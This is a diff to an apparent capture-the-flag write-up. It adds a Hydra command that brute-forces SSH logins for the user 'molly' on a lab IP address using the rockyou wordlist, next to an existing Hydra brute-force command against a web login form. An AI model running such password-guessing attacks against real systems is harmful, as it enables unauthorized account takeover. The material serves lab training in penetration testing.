@@ -17,6 +17,10 @@ hydra -l <username> -P <wordlist> 10.80.144.137 http-post-form "/:username=^USER
 hydra -l molly -P rockyou.txt 10.80.144.137 http-post-form "/login:username=^USER^&password=^PASS^:F=Your username or password is incorrect." -V
 ```
 
+```bash
+hydra -l molly -P /usr/share/wordlists/rockyou.txt 10.80.144.137 -t 64 ssh
+```
+
 
 ---
 ## Flag Breakdown
